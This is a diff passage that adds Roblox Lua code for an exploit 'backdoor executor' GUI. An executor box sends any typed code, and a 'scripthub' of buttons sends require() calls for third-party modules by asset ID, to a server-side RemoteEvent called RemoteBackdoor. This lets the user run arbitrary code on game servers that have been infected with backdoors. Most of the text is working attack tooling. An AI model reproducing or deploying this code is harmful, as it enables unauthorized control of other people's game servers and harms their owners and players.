+	    RemoteBackdoor:FireServer([[require(4823191136):mml("]]..LP.Name..[[")]])
+	end
+end)
+
+--Smoothdrag for MainFrame
+dragify(DraggableFrameMainFrame)
+
+
+
+CloseButton.MouseButton1Click:Connect(function()
+	RCSS:Destroy()
+end)
+
+EXECUTORWINDOWBUTTON.MouseButton1Click:Connect(function()
+	if ExecutorFrame.Visible == false then
+		OthersFrame.Visible = false
+		ScripthubFrame.Visible = false
+		ExecutorFrame.Visible = true
+	end
+end)
+
+OTHERWINDOWBUTTON.MouseButton1Click:Connect(function()
+	if OthersFrame.Visible == false then
+		ExecutorFrame.Visible = false
+		ScripthubFrame.Visible = false
+		OthersFrame.Visible = true
+	end
+end)
+
+SCRIPTHUBWINDOWBUTTON.MouseButton1Click:Connect(function()
+	if ScripthubFrame.Visible == false then
+		ExecutorFrame.Visible = false
+		OthersFrame.Visible = false
+		ScripthubFrame.Visible = true
+	end
+end)
+
+ExecuteButton.MouseButton1Click:Connect(function()
+	if ExecutorTextBox.Text ~= "" and RemoteBackdoor:IsA("RemoteEvent") then
+		RemoteBackdoor:FireServer(ExecutorTextBox.Text)
+	end
+end)
+
+
+
+--Scripthub code
+
+local LocalPlayer = game:GetService("Players").LocalPlayer.Name
+
+WaifuBunny.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(6116526975).waifuwu("]]..LocalPlayer..[[")]])
+end)
+
+PikaX.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(4813227802){"]]..LocalPlayer..[["}]])
+end)
+
+Aftelinehub.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(6405615921).AFTELINEHUB("]]..LocalPlayer..[[")]])
+end)
+
+Johndoehub.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(6305379088)["S"]["T"]["R"]["A"]["N"]["G"]["E"]["R"]("]]..LocalPlayer..[[")]])
+end)
+
+LightningcannonUTG.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(1071722458).load("]]..LocalPlayer..[[")]])
+end)
+
+KasperUTG.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(5152037495).holyshitthisissorarepleasedontfuckingleak("]]..LocalPlayer..[[")]])
+end)
+
+Retrohub.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(6569381693).publicbuild("]]..LocalPlayer..[[", "Retro")]])
+end)
+
+Etherealhub.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(5887966886).EH("]]..LocalPlayer..[[")]])
+end)
+
+Cobraxhub.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(6029971678).eliza("]]..LocalPlayer..[[")]])
+end)
+
+Rainbowhubreborn.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(7261736343):RainbowHub('Rainbow', "]]..LocalPlayer..[[")]])
+end)
+
+Respawn.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[game:GetService("Players").]]..LocalPlayer..[[:LoadCharacter()]])
+end)
+
+R6.MouseButton1Click:Connect(function()
+	RemoteBackdoor:FireServer([[require(3041175937):r6("]]..LocalPlayer..[[")]])
+end)
